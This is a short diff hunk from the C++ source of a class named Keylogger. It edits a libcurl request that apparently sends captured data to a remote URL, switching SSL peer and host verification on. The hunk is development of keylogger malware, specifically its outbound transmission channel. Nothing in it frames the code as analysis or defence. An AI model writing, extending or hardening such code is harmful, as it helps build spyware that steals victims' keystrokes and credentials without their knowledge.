@@ -81,8 +81,8 @@ class Keylogger {
             curl_easy_setopt(curl, CURLOPT_URL, url.c_str());
             curl_easy_setopt(curl, CURLOPT_HTTPHEADER, headers);
             curl_easy_setopt(curl, CURLOPT_TIMEOUT, 10L);
-            curl_easy_setopt(curl, CURLOPT_SSL_VERIFYPEER, 0L);
-            curl_easy_setopt(curl, CURLOPT_SSL_VERIFYHOST, 0L);
+            curl_easy_setopt(curl, CURLOPT_SSL_VERIFYPEER, 1L);
+            curl_easy_setopt(curl, CURLOPT_SSL_VERIFYHOST, 1L);
 
             CURLcode res = curl_easy_perform(curl);
             
